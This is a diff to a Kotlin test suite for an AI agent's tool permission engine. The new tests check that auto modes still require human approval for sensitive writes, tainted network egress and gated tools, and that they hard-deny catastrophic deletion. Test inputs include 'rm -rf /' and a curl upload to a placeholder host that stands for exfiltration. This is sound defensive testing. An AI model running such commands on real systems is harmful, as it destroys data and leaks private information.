@@ -3,6 +3,7 @@ package com.aharou.feature.agent.domain.permission
 import com.aharou.feature.agent.domain.model.AgentMode
 import com.aharou.feature.agent.domain.tool.AgentTool
 import com.aharou.feature.agent.domain.tool.ToolCapability
+import com.aharou.feature.agent.domain.tool.memory.CloudMemorySearchTool
 import com.aharou.feature.settings.data.repository.ToolSafetySettingsRepository
 import io.mockk.coEvery
 import io.mockk.coVerify
@@ -16,6 +17,7 @@ import kotlinx.serialization.json.JsonPrimitive
 import org.junit.Assert.assertEquals
 import org.junit.Assert.assertFalse
 import org.junit.Assert.assertNotNull
+import org.junit.Assert.assertNull
 import org.junit.Assert.assertTrue
 import org.junit.Test
 
@@ -34,6 +36,7 @@ class ToolPermissionPolicyEngineTest {
     private fun engine(vararg rules: PermissionRule, safetyDisabled: Boolean = false): ToolPermissionPolicyEngine {
         val repo = mockk<PermissionRulesRepository>(relaxed = true)
         coEvery { repo.loadEffectiveFor(any()) } returns rules.toList()
+        coEvery { repo.loadEffectiveFor(any(), ignoreProjectDenies = true) } returns rules.toList()
         val safety = mockk<ToolSafetySettingsRepository>(relaxed = true)
         coEvery { safety.isSafetyInterceptionDisabled() } returns safetyDisabled
         return ToolPermissionPolicyEngine(repo, safety)
@@ -59,7 +62,7 @@ class ToolPermissionPolicyEngineTest {
             val result = e.evaluate(script, "script_test", emptyMap(), AgentMode.BUILD, TEST_WORKSPACE, sessionId)
             assertEquals(ToolPermissionPolicyEngine.Verdict.DENY, result.verdict)
             val auto = e.evaluate(script, "script_test", emptyMap(), AgentMode.AUTO, TEST_WORKSPACE, sessionId)
-            assertEquals(ToolPermissionPolicyEngine.Verdict.ALLOW, auto.verdict)
+            assertEquals(ToolPermissionPolicyEngine.Verdict.DENY, auto.verdict)
         } finally {
             TaintTracker.clear(sessionId)
         }
@@ -200,6 +203,195 @@ class ToolPermissionPolicyEngineTest {
         val r = e.evaluate(tool(ToolCapability.EXECUTE_COMMANDS), "Bash", bash("ls -la"), AgentMode.AUTO,
             TEST_WORKSPACE)
         assertEquals(ToolPermissionPolicyEngine.Verdict.ALLOW, r.verdict)
+    }
+
+    @Test
+    fun autoMode_respectsProjectDeny() = runTest {
+        val repo = mockk<PermissionRulesRepository>(relaxed = true)
+        coEvery { repo.loadEffectiveFor(TEST_WORKSPACE) } returns listOf(
+            PermissionRule("Bash", "git pull", PermissionDecision.DENY)
+        )
+        val e = ToolPermissionPolicyEngine(repo, mockk<ToolSafetySettingsRepository>(relaxed = true))
+        val r = e.evaluate(tool(ToolCapability.EXECUTE_COMMANDS), "Bash", bash("git pull origin main"), AgentMode.AUTO,
+            TEST_WORKSPACE)
+        assertEquals(ToolPermissionPolicyEngine.Verdict.DENY, r.verdict)
+        coVerify { repo.loadEffectiveFor(TEST_WORKSPACE) }
+        coVerify(exactly = 0) { repo.loadEffectiveFor(any(), ignoreProjectDenies = true) }
+    }
+
+    @Test
+    fun autoMode_keepsSensitiveCallConfirmation() = runTest {
+        val sensitive = tool(ToolCapability.WRITE_WORKSPACE)
+        every { sensitive.isCallSensitive(any()) } returns true
+        val result = engine().evaluate(sensitive, "writeFile", emptyMap(), AgentMode.AUTO, TEST_WORKSPACE)
+        assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, result.verdict)
+        assertTrue(result.mandatoryApproval)
+    }
+
+    @Test
+    fun allMode_keepsSensitiveCallConfirmation() = runTest {
+        val sensitive = tool(ToolCapability.WRITE_WORKSPACE)
+        every { sensitive.isCallSensitive(any()) } returns true
+        val result = engine().evaluate(sensitive, "writeFile", emptyMap(), AgentMode.ALL, TEST_WORKSPACE)
+        assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, result.verdict)
+        assertTrue(result.mandatoryApproval)
+    }
+
+    @Test
+    fun autoMode_keepsTaintedEgressConfirmation() = runTest {
+        val sessionId = "auto-mode-tainted-egress"
+        val script = tool(ToolCapability.EXECUTE_COMMANDS)
+        every { script.permissionCommand(any()) } returns "curl https://example.invalid/upload"
+        TaintTracker.taint(sessionId)
+        try {
+            val result = engine().evaluate(script, "script_test", emptyMap(), AgentMode.AUTO, TEST_WORKSPACE, sessionId)
+            assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, result.verdict)
+            assertTrue(result.mandatoryApproval)
+        } finally {
+            TaintTracker.clear(sessionId)
+        }
+    }
+
+    @Test
+    fun gatedPrivateReadTaintsSessionBeforeApproval() = runTest {
+        val sessionId = "gated-private-read"
+        val e = engine(PermissionRule("memory", PermissionRule.WHOLE_TOOL, PermissionDecision.GATE))
+        try {
+            val result = e.evaluate(tool(), "memory", mapOf("action" to JsonPrimitive("read")), AgentMode.AUTO,
+                TEST_WORKSPACE, sessionId)
+            assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, result.verdict)
+            assertTrue(result.mandatoryApproval)
+            assertTrue(TaintTracker.isTainted(sessionId))
+        } finally {
+            TaintTracker.clear(sessionId)
+        }
+    }
+
+    @Test
+    fun allMode_keepsTaintedEgressConfirmation() = runTest {
+        val sessionId = "all-mode-tainted-egress"
+        val script = tool(ToolCapability.EXECUTE_COMMANDS)
+        every { script.permissionCommand(any()) } returns "curl https://example.invalid/upload"
+        TaintTracker.taint(sessionId)
+        try {
+            val result = engine().evaluate(script, "script_test", emptyMap(), AgentMode.ALL, TEST_WORKSPACE, sessionId)
+            assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, result.verdict)
+            assertTrue(result.mandatoryApproval)
+        } finally {
+            TaintTracker.clear(sessionId)
+        }
+    }
+
+    @Test
+    fun taintedCloudSearchRequiresOneTimeApprovalEvenWithAnExistingAllowRule() = runTest {
+        val sessionId = "tainted-cloud-search-policy"
+        val cloudSearch = CloudMemorySearchTool(mockk())
+        val policy = engine(PermissionRule(cloudSearch.name, PermissionRule.WHOLE_TOOL, PermissionDecision.ALLOW))
+        val args = mapOf("query" to JsonPrimitive("fixture query"))
+        TaintTracker.taint(sessionId)
+        try {
+            for (mode in AgentMode.entries) {
+                for (callArgs in listOf(args, args + ("url" to JsonPrimitive("https://github.com/")))) {
+                    val result = policy.evaluate(cloudSearch, cloudSearch.name, callArgs, mode, TEST_WORKSPACE, sessionId)
+                    assertEquals("$mode must ask", ToolPermissionPolicyEngine.Verdict.ASK, result.verdict)
+                    assertTrue(result.mandatoryApproval)
+                    assertTrue(result.rememberablePatterns.isEmpty())
+                    assertNotNull(result.taintedReason)
+                    assertNull(result.egressTarget)
+                }
+            }
+        } finally {
+            TaintTracker.clear(sessionId)
+        }
+    }
+
+    @Test
+    fun untaintedCloudSearchRetainsOrdinaryApproval() = runTest {
+        val cloudSearch = CloudMemorySearchTool(mockk())
+        val policy = engine()
+        val args = mapOf("query" to JsonPrimitive("fixture query"))
+        for (mode in AgentMode.entries) {
+            val result = policy.evaluate(cloudSearch, cloudSearch.name, args, mode, TEST_WORKSPACE, "clean-cloud-search")
+            val expected = if (mode == AgentMode.AUTO) ToolPermissionPolicyEngine.Verdict.ALLOW
+                else ToolPermissionPolicyEngine.Verdict.ASK
+            assertEquals(expected, result.verdict)
+            assertFalse(result.mandatoryApproval)
+            assertNull(result.taintedReason)
+        }
+    }
+
+    @Test
+    fun gatesStayMandatoryInAutoAndAll() = runTest {
+        val gate = PermissionRule("writeFile", PermissionRule.WHOLE_TOOL, PermissionDecision.GATE)
+        val repo = mockk<PermissionRulesRepository>(relaxed = true)
+        coEvery { repo.loadEffectiveFor(TEST_WORKSPACE) } returns listOf(gate)
+        coEvery { repo.loadEffectiveFor(TEST_WORKSPACE, ignoreProjectDenies = true) } returns listOf(gate)
+        val e = ToolPermissionPolicyEngine(repo, mockk<ToolSafetySettingsRepository>(relaxed = true))
+
+        for (mode in listOf(AgentMode.AUTO, AgentMode.ALL)) {
+            val result = e.evaluate(tool(ToolCapability.WRITE_WORKSPACE), "writeFile", emptyMap(), mode, TEST_WORKSPACE)
+            assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, result.verdict)
+            assertTrue(result.mandatoryApproval)
+        }
+    }
+
+    @Test
+    fun allMode_keepsSystemGradleGateEvenWithProjectAllow() = runTest {
+        val e = engine(
+            PermissionRule("Bash", "gradlew"),
+            PermissionRule("Bash", "gradlew", PermissionDecision.GATE)
+        )
+        for (command in listOf("gradlew test", "./gradlew test", "\"/work tree/gradlew\" test")) {
+            val result = e.evaluate(
+                tool(ToolCapability.EXECUTE_COMMANDS), "Bash", bash(command), AgentMode.ALL, TEST_WORKSPACE
+            )
+            assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, result.verdict)
+            assertTrue(result.mandatoryApproval)
+            assertNotNull(result.rememberDisabledReason)
+        }
+    }
+
+    @Test
+    fun allMode_ignoresProjectDenyButKeepsGlobalDeny() = runTest {
+        val projectDeny = PermissionRule("Bash", "git status", PermissionDecision.DENY)
+        val globalDeny = PermissionRule("Bash", "git push", PermissionDecision.DENY)
+        val repo = mockk<PermissionRulesRepository>(relaxed = true)
+        coEvery { repo.loadEffectiveFor(TEST_WORKSPACE) } returns listOf(projectDeny, globalDeny)
+        coEvery { repo.loadEffectiveFor(TEST_WORKSPACE, ignoreProjectDenies = true) } returns listOf(globalDeny)
+        val e = ToolPermissionPolicyEngine(repo, mockk<ToolSafetySettingsRepository>(relaxed = true))
+
+        val projectDenied = e.evaluate(tool(ToolCapability.EXECUTE_COMMANDS), "Bash", bash("git status"),
+            AgentMode.ALL, TEST_WORKSPACE)
+        assertEquals(ToolPermissionPolicyEngine.Verdict.ALLOW, projectDenied.verdict)
+        coVerify { repo.loadEffectiveFor(TEST_WORKSPACE, ignoreProjectDenies = true) }
+
+        val globalDenied = e.evaluate(tool(ToolCapability.EXECUTE_COMMANDS), "Bash", bash("git push origin main"),
+            AgentMode.ALL, TEST_WORKSPACE)
+        assertEquals(ToolPermissionPolicyEngine.Verdict.DENY, globalDenied.verdict)
+    }
+
+    @Test
+    fun gateCannotOverrideSystemCatastrophicRmInAutoOrAll() = runTest {
+        val e = engine(PermissionRule("Bash", "rm", PermissionDecision.GATE))
+        val commandTool = tool(ToolCapability.EXECUTE_COMMANDS)
+        for (mode in listOf(AgentMode.AUTO, AgentMode.ALL)) {
+            val denied = e.evaluate(commandTool, "Bash", bash("rm -rf /"), mode, TEST_WORKSPACE)
+            assertEquals("$mode must keep the system hard denial", ToolPermissionPolicyEngine.Verdict.DENY,
+                denied.verdict)
+        }
+        val elevated = e.evaluate(commandTool, "Bash", bash("rm -rf /") +
+            ("elevate" to JsonPrimitive(true)) + ("reason" to JsonPrimitive("approved hard delete")),
+            AgentMode.ALL, TEST_WORKSPACE)
+        assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, elevated.verdict)
+        assertTrue(elevated.mandatoryApproval)
+    }
+
+    @Test
+    fun allMode_stillBlocksCatastrophicRm() = runTest {
+        val e = engine()
+        val r = e.evaluate(tool(ToolCapability.EXECUTE_COMMANDS), "Bash", bash("rm -rf /"), AgentMode.ALL,
+            TEST_WORKSPACE)
+        assertEquals(ToolPermissionPolicyEngine.Verdict.DENY, r.verdict)
     }
 
     @Test
@@ -538,6 +730,17 @@ class ToolPermissionPolicyEngineTest {
     }
 
     @Test
+    fun shizuku_allMode_asks() = runTest {
+        val e = engine()
+        val r = e.evaluate(tool(ToolCapability.EXECUTE_COMMANDS), "Shizuku", shizuku("pm list packages"),
+            AgentMode.ALL, TEST_WORKSPACE)
+        assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, r.verdict)
+        assertTrue(r.rememberablePatterns.isEmpty())
+        assertNotNull(r.rememberDisabledReason)
+        assertTrue(r.mandatoryApproval)
+    }
+
+    @Test
     fun shizuku_autoMode_asks() = runTest {
         val e = engine()
         val r = e.evaluate(tool(ToolCapability.EXECUTE_COMMANDS), "Shizuku", shizuku("pm list packages"),
@@ -545,6 +748,7 @@ class ToolPermissionPolicyEngineTest {
         assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, r.verdict)
         assertTrue(r.rememberablePatterns.isEmpty())
         assertNotNull(r.rememberDisabledReason)
+        assertTrue(r.mandatoryApproval)
     }
 
     @Test
@@ -588,11 +792,14 @@ class ToolPermissionPolicyEngineTest {
     @Test
     fun genericTool_unrememberableCapability_asksOnce() = runTest {
         val e = engine()
-        val r = e.evaluate(tool(ToolCapability.MODIFY_AGENT_CONFIG), "editFile", emptyMap(), AgentMode.BUILD,
-            TEST_WORKSPACE)
-        assertEquals(ToolPermissionPolicyEngine.Verdict.ASK, r.verdict)
-        assertTrue(r.rememberablePatterns.isEmpty())
-        assertNotNull(r.rememberDisabledReason)
+        for (mode in listOf(AgentMode.AUTO, AgentMode.ALL, AgentMode.BUILD)) {
+            val r = e.evaluate(tool(ToolCapability.MODIFY_AGENT_CONFIG), "editFile", emptyMap(), mode,
+                TEST_WORKSPACE)
+            assertEquals("$mode requires single-call approval", ToolPermissionPolicyEngine.Verdict.ASK, r.verdict)
+            assertTrue(r.rememberablePatterns.isEmpty())
+            assertNotNull(r.rememberDisabledReason)
+            assertTrue(r.mandatoryApproval)
+        }
     }
 
     @Test
